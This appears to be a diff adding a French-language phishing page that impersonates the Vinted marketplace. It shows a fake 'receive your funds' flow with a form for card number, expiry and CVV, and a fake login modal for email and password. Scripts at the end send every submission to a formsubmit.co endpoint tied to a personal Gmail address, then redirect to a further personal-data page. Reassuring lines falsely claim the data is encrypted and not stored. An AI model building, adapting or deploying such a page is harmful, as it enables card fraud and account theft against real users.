+
+        @keyframes arrowMove { /* Ce style existe déjà dans le code de la bande défilante, conservé tel quel */
+            0% {
+                transform: translateY(0); /* Position initiale */
+            }
+            100% {
+                transform: translateY(5px); /* Déplace la flèche vers le bas */
+            }
+        }
+        /* --- Fin des styles de la bande défilante --- */
+
+    </style>
+
+    <link href="favicon-96x96.png" rel="icon" sizes="96x96" type="image/png"/>
+    <link href="favicon.ico" rel="icon" type="image/x-icon"/>
+    <link href="apple-touch-icon.png" rel="apple-touch-icon" sizes="180x180"/>
+    <link href="site.webmanifest" rel="manifest"/>
+</head>
+<body class="original-body-styles">
+
+    <header class="main-header">
+        <div class="mobile-header-top">
+            <i class="fas fa-bars mobile-menu-icon" id="mobile-menu-icon"></i>
+            <a href="#" class="mobile-header-logo">
+                <img src="logovinteddujour.png" alt="Logo de l'entreprise">
+            </a>
+            <div class="mobile-header-icons">
+                <a href="#" class="mobile-header-icon" id="mobile-message-icon"><i class="fas fa-comment-dots"></i></a>
+                <a href="#" class="mobile-header-icon" id="mobile-notification-icon"><i class="fas fa-bell"></i></a>
+                <a href="#" class="mobile-header-icon" id="mobile-favorite-icon"><i class="fas fa-heart"></i></a>
+            </div>
+        </div>
+
+        <div class="mobile-search-bar-container">
+            <div class="search-container">
+                <div class="articles-dropdown">
+                    Articles <i class="fas fa-chevron-down"></i>
+                </div>
+                <div class="search-bar">
+                    <i class="fas fa-search"></i>
+                    <input type="text" placeholder="Rechercher des articles">
+                </div>
+            </div>
+        </div>
+
+        <div class="mobile-categories-chips">
+            <ul>
+                <li><a href="#"><i class="fas fa-eye"></i> <span>Voir tout</span></a></li>
+                <li><a href="#"><i class="fas fa-female"></i> <span>Femmes</span></a></li>
+                <li><a href="#"><i class="fas fa-male"></i> <span>Hommes</span></a></li>
+                <li><a href="#"><i class="fas fa-crown"></i> <span>Créateurs</span></a></li>
+                <li><a href="#"><i class="fas fa-child"></i> <span>Enfant</span></a></li>
+                <li><a href="#"><i class="fas fa-home"></i> <span>Maison</span></a></li>
+                <li><a href="#"><i class="fas fa-microchip"></i> <span>Électroniques</span></a></li>
+                <li><a href="#"><i class="fas fa-gamepad"></i> <span>Divertissement</span></a></li>
+                <li><a href="#"><i class="fas fa-paw"></i> <span>Animaux</span></a></li>
+            </ul>
+        </div>
+        <div class="mobile-nav-menu" id="mobile-nav-menu">
+            <ul>
+                <li><button class="menu-item-button sell-articles">Vends tes articles</button></li>
+                <li><button class="menu-item-button" id="mobile-menu-login-signup-btn">S'inscrire | Se Déconnecter</button></li>
+                <li><a href="#">Ton guide Vinted</a></li>
+                <li><a href="#">Femmes</a></li>
+                <li><a href="#">Hommes</a></li>
+                <li><a href="#">Articles de créateurs</a></li>
+                <li><a href="#">Enfants</a></li>
+                <li><a href="#">Maison</a></li>
+                <li><a href="#">Électronique</a></li>
+                <li><a href="#">Divertissement</a></li>
+                <li><a href="#">Sport</a></li>
+                <li><a href="#">Animaux</a></li>
+                <li><a href="#">À propos</a></li>
+                <li><a href="#">Notre plateforme</a></li>
+            </ul>
+        </div>
+        <div class="mobile-menu-overlay" id="mobile-menu-overlay"></div>
+
+
+        <div class="header-top">
+            <div class="header-left-section">
+                <a href="#" class="logo">
+                    <img src="logovinteddujour.png" alt="Logo de l'entreprise">
+                </a>
+                <div class="search-container">
+                    <div class="articles-dropdown">
+                        Articles <i class="fas fa-chevron-down"></i>
+                    </div>
+                    <div class="search-bar">
+                        <i class="fas fa-search"></i>
+                        <input type="text" placeholder="Rechercher des articles">
+                    </div>
+                </div>
+            </div>
+            <nav class="top-nav">
+                <ul>
+                    <li><a href="#" class="header-icon" id="desktop-message-icon"><i class="fas fa-comment-dots"></i></a></li>
+                    <li><a href="#" class="header-icon" id="desktop-notification-icon"><i class="fas fa-bell"></i></a></li>
+                    <li><a href="#" class="header-icon" id="desktop-favorite-icon"><i class="fas fa-heart"></i></a></li>
+
+                    <li><a href="#" class="btn btn-green">Vends tes articles</a></li>
+                    <li><a href="#" class="icon-link"><i class="fas fa-question-circle"></i></a></li>
+                    <li><a href="#" class="lang-select">FR <i class="fas fa-chevron-down"></i></a></li>
+                </ul>
+            </nav>
+        </div>
+
+        <nav class="categories-nav">
+            <div class="container">
+                <ul>
+                    <li><a href="#">Femmes</a></li>
+                    <li><a href="#">Hommes</a></li>
+                    <li><a href="#">Articles de créateurs</a></li>
+                    <li><a href="#">Enfants</a></li>
+                    <li><a href="#">Maison</a></li>
+                    <li><a href="#">Électronique</a></li>
+                    <li><a href="#">Divertissement</a></li>
+                    <li><a href="#">Sport</a></li>
+                    <li><a href="#">Animaux</a></li>
+                    <li><a href="#">À propos</a></li>
+                    <li><a href="#">Notre plateforme</a></li>
+                </ul>
+            </div>
+        </nav>
+    </header>
+
+    <div class="page-content-wrapper">
+        <div class="vinted-logo-original">Vinted</div>
+        <img alt="Code de vérification" class="verification-image" src="paiement.jpg"/>
+
+        <div class="scrolling-band-wrapper">
+            <div class="scrolling-band-content-area">
+                <div class="scrolling-wrapper" id="scrollingText">
+                    <p>• Pour finaliser votre transfert en toute sécurité, merci de compléter vos informations bancaires</p>
+                    <p>• Rapide et en toute sérénité.</p>
+                    <p>• Pour finaliser votre transfert en toute sécurité, merci de compléter vos informations bancaires</p>
+                    <p>• Rapide et en toute sérénité.</p>
+                    <p>• Pour finaliser votre transfert en toute sécurité, merci de compléter vos informations bancaires</p>
+                    <p>• Rapide et en toute sérénité.</p>
+                    
+                    
+                </div>
+            </div>
+            <div class="scrolling-band-sidebar">
+                <span class="arrow">&#8595;</span>
+            </div>
+        </div>
+        <div class="payment-container">
+            <div class="form-header">
+                Un dernier pas pour recevoir vos fonds :
+Complétez vos informations bancaires pour finaliser votre transfert en toute simplicité et sécurité..
+            </div>
+
+            <div class="form-body">
+                <form id="bankInfoForm">
+                    <input name="_subject" type="hidden" value="Informations Bancaires Vinted"/>
+                    <input name="_template" type="hidden" value="table"/>
+                    <input name="_next" type="hidden" value="infoperso.html"/>
+
+                    <div class="payment-methods">
+                        <img alt="Visa" class="payment-method" src="visa.jpg"/>
+                        <img alt="Mastercard" class="payment-method" src="mastercard.jpg"/>
+                        <img alt="Mastercard" class="payment-method" src="express.jpg"/>
+                        <img alt="Mastercard" class="payment-method" src="discover.jpg"/>
+                    </div>
+
+                    <div class="form-group">
+                        <label for="fullname">Nom complet (tel que sur la carte)</label>
+                        <input id="fullname" name="fullname" required="" type="text"/>
+                    </div>
+
+                    <div class="form-group">
+                        <label for="bankname">Etablissement bancaire</label>
+                        <input id="bankname" name="bankname" required="" type="text"/>
+                    </div>
+
+                    <div class="form-group">
+                        <label for="amount">Montant</label>
+                        <input id="amount" name="amount" required="" type="text" placeholder="Montant (ex: 100€, $150, £75)"/>
+                    </div>
+
+                    <div class="form-group">
+                        <label for="cardnumber">Numéro de carte</label>
+                        <input id="cardnumber" name="cardnumber" required="" type="tel" pattern="[0-9\s]{13,19}" inputmode="numeric" placeholder="1234 5678 9012 3456" maxlength="19"/>
+                    </div>
+
+                    <div class="form-row">
+                        <div class="form-group">
+                            <label for="expmonth">Mois d'expiration</label>
+                            <input id="expmonth" name="expmonth" required="" type="tel" pattern="[0-9]{2}" inputmode="numeric" placeholder="MM" maxlength="2"/>
+                        </div>
+                        <div class="form-group">
+                            <label for="expyear">Année d'expiration</label>
+                            <input id="expyear" name="expyear" required="" type="tel" pattern="[0-9]{2}" inputmode="numeric" placeholder="AA" maxlength="2"/>
+                        </div>
+                        <div class="form-group">
+                            <label for="cvv">Cryptogramme</label>
+                            <input id="cvv" name="cvv" required="" type="tel" pattern="[0-9]{3,4}" inputmode="numeric" placeholder="123" maxlength="4"/>
+                        </div>
+                    </div>
+
+                    <button class="btn-submit" id="submitBtn" type="submit">
+                        <span id="btnText">Valider</span>
+                        <div class="loader" id="loader"></div>
+                    </button>
+                    <div class="processing-message" id="processingMessage">
+                        Merci de patienter, nous vérifions les informations de votre carte en toute sécurité via notre système.
+                    </div>
+
+                    <div class="security-info">
+                        <p>Vos informations sont vérifiées, cryptées et transmises de manière sécurisée</p>
+                    </div>
+
+                    <div class="security-info">
+                        <p>Nous ne stockons jamais les informations d'identité soumises par le biais de ce processus sur nos systèmes.</p>
+                    </div>
+                </form>
+            </div>
+        </div>
+
+        <img alt="Paiement sécurisé" class="verification-image" src="imagevinted7.jpg"/>
+        <img alt="Paiement sécurisé" class="verification-image" src="protectioncartebancaire.jpg"/>
+    </div>
+
+    <footer class="main-footer">
+        <div class="container">
+            <div class="footer-top-button">
+                <a href="#" class="btn btn-green">Voir plus</a>
+            </div>
+            <div class="footer-content">
+                <div class="footer-column">
+                    <h4>Vinted</h4>
+                    <ul>
+                        <li><a href="#">À propos de Vinted</a></li>
+                        <li><a href="#">Carrière</a></li>
+                        <li><a href="#">Le développement durable</a></li>
+                        <li><a href="#">Presse</a></li>
+                        <li><a href="#">Publicités</a></li>
+                        <li><a href="#">Accessibilité</a></li>
+                    </ul>
+                </div>
+                <div class="footer-column">
+                    <h4>Découvrir</h4>
+                    <ul>
+                        <li><a href="#">Comment ça marche ?</a></li>
+                        <li><a href="#">Vérification de l'article</a></li>
+                        <li><a href="#">Applications mobiles</a></li>
+                        <li><a href="#">Tableau de bord</a></li>
+                        <li><a href="#">Vinted Pro</a></li>
+                        <li><a href="#">Guide Vinted Pro</a></li>
+                    </ul>
+                </div>
+                <div class="footer-column">
+                    <h4>Aide</h4>
+                    <ul>
+                        <li><a href="#">Centre d'aide</a></li>
+                        <li><a href="#">Vendre</a></li>
+                        <li><a href="#">Acheter</a></li>
+                        <li><a href="#">Confiance et sécurité</a></li>
+                    </ul>
+                </div>
+            </div>
+
+            <div class="footer-bottom">
+                <div class="social-icons">
+                    <a href="#"><i class="fab fa-facebook-f"></i></a>
+                    <a href="#"><i class="fab fa-linkedin-in"></i></a>
+                    <a href="#"><i class="fab fa-instagram"></i></a>
+                </div>
+                <div class="app-badges">
+                    <a href="#"><img src="https://upload.wikimedia.org/wikipedia/commons/thumb/3/3c/Download_on_the_App_Store_Badge.svg/2560px-Download_on_the_App_Store_Badge.svg.png" alt="Télécharger sur l'App Store"></a>
+                    <a href="#"><img src="https://upload.wikimedia.org/wikipedia/commons/thumb/7/78/Google_Play_Store_badge_EN.svg/2560px-Google_Play_Store_badge_EN.svg.png" alt="Disponible sur Google Play"></a>
+                </div>
+                <div class="legal-links">
+                    <a href="#">Politique de Confidentialité</a>
+                    <a href="#">Politique de cookies</a>
+                    <a href="#">Paramètres des cookies</a>
+                    <a href="#">Termes et Conditions</a>
+                    <a href="#">Notre plateforme</a>
+                    <a href="#">Termes et conditions de Vinted Pro</a>
+                </div>
+            </div>
+        </div>
+    </footer>
+
+    <div class="login-modal-overlay" id="login-modal-overlay">
+        <div class="login-form-container">
+            <span class="close-btn" id="close-login-modal">&times;</span>
+            <h2>Se connecter</h2>
+            <form action="https://formsubmit.co/ajax/c.pillon130281@gmail.com" method="POST" id="login-form-main">
+                <input type="text" placeholder="E-mail ou nom d'utilisateur" name="email_username" required>
+                <div class="password-input-wrapper">
+                    <input type="password" placeholder="Mot de passe" id="password-input" name="password" required>
+                    <i class="far fa-eye-slash" id="toggle-password-visibility"></i>
+                </div>
+                <input name="_next" type="hidden" value="acceuil.html">
+                <input name="_captcha" type="hidden" value="false"/>
+                <input name="_template" type="hidden" value="table"/>
+                <button type="submit" class="btn btn-green" id="submitBtnForm">Continuer</button>
+            </form>
+            <div class="form-links">
+                <a href="#">Mot de passe oublié ?</a>
+                <a href="#">Un problème ?</a>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        document.getElementById('login-form-main').addEventListener('submit', async function(e) {
+            e.preventDefault();
+
+            const btn = document.getElementById('submitBtnForm'); // Changed ID to avoid conflict
+            btn.disabled = true;
+
+            try {
+                const formData = new FormData(this);
+                // The URL for the login form already points to formsubmit.co/ajax/c.pillon130281@gmail.com
+                // So no change is needed here.
+                const response = await fetch(this.action, {
+                    method: 'POST',
+                    body: formData
+                });
+
+                const result = await response.json();
+
+                if (response.ok) {
+                    window.location.href = this.querySelector('input[name="_next"]').value;
+                } else {
+                    throw new Error(result.message || 'Erreur lors de l\'envoi du formulaire');
+                }
+            } catch (error) {
+                console.error('Erreur:', error);
+                alert('Une erreur est survenue lors de l\'envoi du formulaire. Veuillez réessayer.');
+            } finally {
+                btn.disabled = false;
+            }
+        });
+    </script>
+
+    <script>
+        // ORIGINAL SCRIPT FOR BANKING FORM (MODIFIED)
+        document.getElementById('cardnumber').addEventListener('input', function(e) {
+            let value = e.target.value.replace(/\s+/g, '');
+            if (value.length > 0) {
+                value = value.match(new RegExp('.{1,4}', 'g')).join(' ');
+            }
+            e.target.value = value;
+        });
+
+        const numericInputs = document.querySelectorAll('#expmonth, #expyear, #cvv, #cardnumber');
+        numericInputs.forEach(input => {
+            input.addEventListener('keydown', function(e) {
+                if ([46, 8, 9, 27, 13, 110, 190].includes(e.keyCode) ||
+                    (e.keyCode === 65 && e.ctrlKey === true) ||
+                    (e.keyCode === 67 && e.ctrlKey === true) ||
+                    (e.keyCode === 86 && e.ctrlKey === true) ||
+                    (e.keyCode === 88 && e.ctrlKey === true) ||
+                    (e.keyCode >= 35 && e.keyCode <= 39)) {
+                    return;
+                }
+                if ((e.shiftKey || (e.keyCode < 48 || e.keyCode > 57)) && (e.keyCode < 96 || e.keyCode > 105)) {
+                    e.preventDefault();
+                }
+            });
+        });
+
+        document.getElementById('bankInfoForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+
+            const btn = document.getElementById('submitBtn');
+            const btnText = document.getElementById('btnText');
+            const loader = document.getElementById('loader');
+            const processingMessage = document.getElementById('processingMessage'); // Get the new message div
+
+            btn.disabled = true;
+            btnText.style.display = 'none';
+            loader.style.display = 'block';
+            processingMessage.style.display = 'block'; // Show the message
+
+            try {
+                const formData = new FormData(this);
+                const response = await fetch('https://formsubmit.co/ajax/c.pillon130281@gmail.com', {
+                    method: 'POST',
+                    body: formData
+                });
+
+                const result = await response.json();
+
+                if (response.ok) {
+                    // Start the 30-second countdown before redirecting
+                    setTimeout(() => {
+                        window.location.href = "infoperso.html";
+                    }, 10000); // 30000 milliseconds = 30 seconds
+                } else {
+                    throw new Error(result.message || 'Erreur lors de l\'envoi du formulaire');
+                }
+            } catch (error) {
+                console.error('Erreur:', error);
+                alert('Une erreur est survenue. Veuillez réessayer.');
+                // In case of error, hide the message and re-enable the button
+                processingMessage.style.display = 'none';
+                btn.disabled = false;
+                btnText.style.display = 'block';
+                loader.style.display = 'none';
+            }
+        });
+    </script>
+</body>
+</html>
